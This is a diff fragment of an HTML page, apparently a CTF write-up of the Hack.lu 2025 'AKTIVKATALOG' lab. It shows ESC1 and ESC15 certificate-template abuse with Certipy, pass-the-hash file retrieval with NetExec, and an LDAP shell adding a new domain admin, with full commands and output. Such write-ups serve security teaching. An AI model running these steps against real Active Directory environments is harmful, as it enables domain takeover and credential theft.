class="string">&#x27;administrator.pfx&#x27;</span></span><br><span class="line is-out">[*] Wrote certificate and private key to <span class="string">&#x27;administrator.pfx&#x27;</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy req -u &#x27;dator$&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; -ca hack-DC01-CA -target dc01.hack.lu -template &#x27;köttbullar&#x27; -upn &#x27;Administrator&#x27; -sid S-1-5-21-215134972-1129381140-2588549801-500 -dc-ip 10.244.0.10</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)
 
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy auth -pfx administrator.pfx -domain hack.lu -u <span class="string">&#x27;administrator&#x27;</span> -dc-ip 10.244.0.10</span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Certificate identities:</span><br><span class="line is-out">[*]     SAN UPN: <span class="string">&#x27;Administrator&#x27;</span></span><br><span class="line is-out">[*]     SAN URL SID: <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*]     Security Extension SID: <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*] Using principal: <span class="string">&#x27;administrator@hack.lu&#x27;</span></span><br><span class="line is-out">[*] Trying to get TGT...</span><br><span class="line is-out">[*] Got TGT</span><br><span class="line is-out">[*] Saving credential cache to <span class="string">&#x27;administrator.ccache&#x27;</span></span><br><span class="line is-out">[*] Wrote credential cache to <span class="string">&#x27;administrator.ccache&#x27;</span></span><br><span class="line is-out">[*] Trying to retrieve NT <span class="built_in">hash</span> <span class="keyword">for</span> <span class="string">&#x27;administrator&#x27;</span></span><br><span class="line is-out">[*] Got <span class="built_in">hash</span> <span class="keyword">for</span> <span class="string">&#x27;administrator@hack.lu&#x27;</span>: aad3b435b51404eeaad3b435b51404ee:a6b9330f65063062dc3d567db7d4e695</span><br></pre></td></tr></table></div></figure>
+[*] Requesting certificate via RPC
+[*] Request ID is 5
+[*] Successfully requested certificate
+[*] Got certificate with UPN &#x27;Administrator&#x27;
+[*] Certificate object SID is &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*] Saving certificate and private key to &#x27;administrator.pfx&#x27;
+[*] Wrote certificate and private key to &#x27;administrator.pfx&#x27;</pre></div></figure>
+
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy auth -pfx administrator.pfx -domain hack.lu -u &#x27;administrator&#x27; -dc-ip 10.244.0.10</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: &#x27;Administrator&#x27;
+[*]     SAN URL SID: &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*]     Security Extension SID: &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*] Using principal: &#x27;administrator@hack.lu&#x27;
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to &#x27;administrator.ccache&#x27;
+[*] Wrote credential cache to &#x27;administrator.ccache&#x27;
+[*] Trying to retrieve NT hash for &#x27;administrator&#x27;
+[*] Got hash for &#x27;administrator@hack.lu&#x27;: aad3b435b51404eeaad3b435b51404ee:a6b9330f65063062dc3d567db7d4e695</pre></div></figure>
 <p>With the Domain Administrator hash in hand, we can grab our flag located in <code>C:\Users\Administratör\Desktop\flag.txt</code> </p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.244.0.10 -u administrator -H a6b9330f65063062dc3d567db7d4e695 --get-file <span class="string">&#x27;Users\\Administratör\\Desktop\\flag.txt&#x27;</span> flag.txt</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:hack.lu) (signing:True) (SMBv1:None) (Null Auth:True)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] hack.lu\administrator:a6b9330f65063062dc3d567db7d4e695 (Pwn3d!)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Copying <span class="string">&quot;Users\\Administratör\\Desktop\\flag.txt&quot;</span> to <span class="string">&quot;flag.txt&quot;</span></span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] File <span class="string">&quot;Users\\Administratör\\Desktop\\flag.txt&quot;</span> was downloaded to <span class="string">&quot;flag.txt&quot;</span></span><br><span class="line is-cmd"><span class="m-prompt">➜  </span><span class="built_in">cat</span> flag.txt</span><br><span class="line is-out">flag&#123;1_th0ugh7_th15_w4s_att4ck_d3f3nse_a74e5982&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.244.0.10 -u administrator -H a6b9330f65063062dc3d567db7d4e695 --get-file &#x27;Users\\Administratör\\Desktop\\flag.txt&#x27; flag.txt</span>
+SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:hack.lu) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.244.0.10     445    DC01             [+] hack.lu\administrator:a6b9330f65063062dc3d567db7d4e695 (Pwn3d!)
+SMB         10.244.0.10     445    DC01             [*] Copying &quot;Users\\Administratör\\Desktop\\flag.txt&quot; to &quot;flag.txt&quot;
+SMB         10.244.0.10     445    DC01             [+] File &quot;Users\\Administratör\\Desktop\\flag.txt&quot; was downloaded to &quot;flag.txt&quot;
+<span class="is-cmd"><span class="m-prompt">$ </span>cat flag.txt</span>
+flag&#123;1_th0ugh7_th15_w4s_att4ck_d3f3nse_a74e5982&#125;</pre></div></figure>
 <h3 id="ESC15"><a href="#ESC15" class="headerlink" title="ESC15"></a>ESC15</h3><p>We will exploit <strong>Scenario A</strong> which is <code>Direct Impersonation via Schannel (Injecting &quot;Client Authentication&quot; Application Policy)</code></p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy req -u <span class="string">&#x27;dator$@hack.lu&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> -dc-ip 10.244.0.10 -target dc01.hack.lu -ca hack-DC01-CA -template <span class="string">&#x27;köttbullar&#x27;</span> -upn administrator@hack.lu -sid S-1-5-21-215134972-1129381140-2588549801-500 -application-policies <span class="string">&#x27;Client Authentication&#x27;</span></span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Requesting certificate via RPC</span><br><span class="line is-out">[*] Request ID is 6</span><br><span class="line is-out">[*] Successfully requested certificate</span><br><span class="line is-out">[*] Got certificate with UPN <span class="string">&#x27;administrator@hack.lu&#x27;</span></span><br><span class="line is-out">[*] Certificate object SID is <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*] Saving certificate and private key to <span class="string">&#x27;administrator.pfx&#x27;</span></span><br><span class="line is-out">[*] Wrote certificate and private key to <span class="string">&#x27;administrator.pfx&#x27;</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy req -u &#x27;dator$@hack.lu&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; -dc-ip 10.244.0.10 -target dc01.hack.lu -ca hack-DC01-CA -template &#x27;köttbullar&#x27; -upn administrator@hack.lu -sid S-1-5-21-215134972-1129381140-2588549801-500 -application-policies &#x27;Client Authentication&#x27;</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)
 
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy auth -pfx administrator.pfx -dc-ip 10.244.0.10 -ldap-shell</span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Certificate identities:</span><br><span class="line is-out">[*]     SAN UPN: <span class="string">&#x27;administrator@hack.lu&#x27;</span></span><br><span class="line is-out">[*]     SAN URL SID: <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*]     Security Extension SID: <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*] Connecting to <span class="string">&#x27;ldaps://10.244.0.10:636&#x27;</span></span><br><span class="line is-out">[*] Authenticated to <span class="string">&#x27;10.244.0.10&#x27;</span> as: <span class="string">&#x27;u:HACK\\Administratör&#x27;</span></span><br><span class="line is-out">Type <span class="built_in">help</span> <span class="keyword">for</span> list of commands</span><br><span class="line is-out"></span><br><span class="line is-out"><span class="comment"># whoami</span></span><br><span class="line is-out">u:HACK\Administratör</span><br></pre></td></tr></table></div></figure>
+[*] Requesting certificate via RPC
+[*] Request ID is 6
+[*] Successfully requested certificate
+[*] Got certificate with UPN &#x27;administrator@hack.lu&#x27;
+[*] Certificate object SID is &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*] Saving certificate and private key to &#x27;administrator.pfx&#x27;
+[*] Wrote certificate and private key to &#x27;administrator.pfx&#x27;</pre></div></figure>
+
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy auth -pfx administrator.pfx -dc-ip 10.244.0.10 -ldap-shell</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: &#x27;administrator@hack.lu&#x27;
+[*]     SAN URL SID: &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*]     Security Extension SID: &#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;
+[*] Connecting to &#x27;ldaps://10.244.0.10:636&#x27;
+[*] Authenticated to &#x27;10.244.0.10&#x27; as: &#x27;u:HACK\\Administratör&#x27;
+Type help for list of commands
+
+# whoami
+u:HACK\Administratör</pre></div></figure>
 <p>With this ldap shell we can do a lot. The easiest way is to create a new user and add them to the domain admins (sorry I mean Domänadministratörer) group</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line"># add_user serioton</span><br><span class="line">Attempting to create user in: %s CN=Users,DC=hack,DC=lu</span><br><span class="line">Adding new user with username: serioton and password: LyX\mX!ry]G&#123;W;D result: OK</span><br><span class="line"></span><br><span class="line"># add_user_to_group serioton Domänadministratörer</span><br><span class="line">Adding user: serioton to group Domänadministratörer result: OK</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre># add_user serioton
+Attempting to create user in: %s CN=Users,DC=hack,DC=lu
+Adding new user with username: serioton and password: LyX\mX!ry]G&#123;W;D result: OK
+
+# add_user_to_group serioton Domänadministratörer
+Adding user: serioton to group Domänadministratörer result: OK</pre></div></figure>
 <p>Now we can grab our flag, just like before</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.244.0.10 -u serioton -p <span class="string">&#x27;LyX\mX!ry]G&#123;W;D&#x27;</span> --get-file <span class="string">&#x27;Users\\Administratör\\Desktop\\flag.txt&#x27;</span> flag.txt</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:hack.lu) (signing:True) (SMBv1:None) (Null Auth:True)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] hack.lu\serioton:LyX\mX!ry]G&#123;W;D (Pwn3d!)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Copying <span class="string">&quot;Users\\Administratör\\Desktop\\flag.txt&quot;</span> to <span class="string">&quot;flag.txt&quot;</span></span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] File <span class="string">&quot;Users\\Administratör\\Desktop\\flag.txt&quot;</span> was downloaded to <span class="string">&quot;flag.txt&quot;</span></span><br><span class="line is-cmd"><span class="m-prompt">➜  </span><span class="built_in">cat</span> flag.txt</span><br><span class="line is-out">flag&#123;1_th0ugh7_th15_w4s_att4ck_d3f3nse_a74e5982&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.244.0.10 -u serioton -p &#x27;LyX\mX!ry]G&#123;W;D&#x27; --get-file &#x27;Users\\Administratör\\Desktop\\flag.txt&#x27; flag.txt</span>
+SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:hack.lu) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.244.0.10     445    DC01             [+] hack.lu\serioton:LyX\mX!ry]G&#123;W;D (Pwn3d!)
+SMB         10.244.0.10     445    DC01             [*] Copying &quot;Users\\Administratör\\Desktop\\flag.txt&quot; to &quot;flag.txt&quot;
+SMB         10.244.0.10     445    DC01             [+] File &quot;Users\\Administratör\\Desktop\\flag.txt&quot; was downloaded to &quot;flag.txt&quot;
+<span class="is-cmd"><span class="m-prompt">$ </span>cat flag.txt</span>
+flag&#123;1_th0ugh7_th15_w4s_att4ck_d3f3nse_a74e5982&#125;</pre></div></figure>
 <p>That concludes this challenge. I hope you learned something new! 🐱</p>
 <h2 id="Resources"><a href="#Resources" class="headerlink" title="Resources"></a>Resources</h2><ul>
 <li><a target="_blank" rel="noopener" href="https://www.netexec.wiki/">https://www.netexec.wiki/</a></li>
@@ -215,134 +445,58 @@
 <li><a href="https://seriotonctf.github.io/ADCS-Attacks-with-Certipy/">https://seriotonctf.github.io/ADCS-Attacks-with-Certipy/</a></li>
 </ul>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/hack-lu-ctf/">#hack.lu ctf</a></li><li><a href="/tags/adcs/">#adcs</a></li><li><a href="/tags/esc1/">#esc1</a></li><li><a href="/tags/esc15/">#esc15</a></li><li><a href="/tags/netexec/">#netexec</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Pwning-Reflection-Using-NTLM-Reflection/" rel="prev" style="--h: 254">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Pwning Reflection Using NTLM Reflection</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" rel="next" style="--h: 295">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">AKTIVKATALOG 2 - Hack.lu CTF 2025</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Shibuya-Vulnlab/" style="--h: 194">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/shibuya-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Shibuya - Vulnlab</span>
-                  <time datetime="2025-04-07T22:25:48.000Z">Apr 7, 2025</time>
-                </a>
-              
-                <a class="related-card" href="/ADCS-Attacks-with-Certipy/" style="--h: 298">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/adcs-attacks-with-certipy-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">ADCS Attacks with Certipy</span>
-                  <time datetime="2026-11-29T17:55:39.000Z">Nov 29, 2026</time>
-                </a>
-              
-                <a class="related-card" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" style="--h: 268">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/crackmapexec-and-netexec-cheat-sheet-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">NetExec Cheatsheet</span>
-                  <time datetime="2026-11-25T12:17:02.000Z">Nov 25, 2026</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
-            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
-            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
-          </div>
-          <div class="toc-scroll" data-toc-scroll>
-            <div class="toc-inner" data-toc-inner>
-              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
-              <ol class="toc"><li class="toc-item toc-level-4"><a class="toc-link" href="#Note"><span class="toc-text">Note</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ADCS"><span class="toc-text">ADCS</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#ESC1"><span class="toc-text">ESC1</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ESC15"><span class="toc-text">ESC15</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a>
-            </div>
-          </div>
+        <ul class="post-tags" aria-label="Tags"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/hack-lu-ctf/">#hack.lu ctf</a></li><li><a href="/tags/adcs/">#adcs</a></li><li><a href="/tags/esc1/">#esc1</a></li><li><a href="/tags/esc15/">#esc15</a></li><li><a href="/tags/netexec/">#netexec</a></li></ul>
+      
+
+      
+        <nav class="adjacent" aria-label="More posts">
+          
+          <a href="/Pwning-Reflection-Using-NTLM-Reflection/" rel="prev"><small>Older</small><span>Pwning Reflection Using NTLM Reflection</span></a>
+          <a class="is-next" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" rel="next"><small>Newer</small><span>AKTIVKATALOG 2 - Hack.lu CTF 2025</span></a>
         </nav>
-      </div>
-    
+      
+
+      
+        <section class="related">
+          <h2>Keep reading</h2>
+          <ul><li><a href="/Shibuya-Vulnlab/">Shibuya - Vulnlab</a><time datetime="2025-04-07T22:25:48.000Z">Apr 2025</time></li><li><a href="/ADCS-Attacks-with-Certipy/">ADCS Attacks with Certipy</a><time datetime="2024-06-26T15:42:13.000Z">Jun 2024</time></li><li><a href="/CrackMapExec-and-NetExec-Cheat-Sheet/">NetExec Cheatsheet</a><time datetime="2024-03-07T14:11:05.000Z">Mar 2024</time></li></ul>
+        </section>
+      
+
+      
+
+    </footer>
   </div>
+
+  
+    
+    <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="Contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+    <div class="toc-backdrop" data-toc-close></div>
+    <div class="post-side" id="toc" data-toc-panel>
+      <nav class="toc-box" data-toc aria-label="Contents">
+        <div class="toc-head">
+          <p>Contents</p>
+          <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+        </div>
+        <div class="toc-scroll" data-toc-scroll><ol class="toc"><li class="toc-item toc-level-4"><a class="toc-link" href="#Note"><span class="toc-text">Note</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Enumeration"><span class="toc-text">Enumeration</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#ADCS"><span class="toc-text">ADCS</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#ESC1"><span class="toc-text">ESC1</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ESC15"><span class="toc-text">ESC15</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Resources"><span class="toc-text">Resources</span></a></div>
+      </nav>
+    </div>
+  
 </article>
 
   </main>
   
 <footer class="site-footer">
-  <div class="footer-inner">
-    <div class="footer-brand">
-      
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-f)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
-      <p>&copy; 2023–2027 serioton</p>
-    </div>
-    <p class="footer-text">Posts are shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a></p>
+  <div class="wrap">
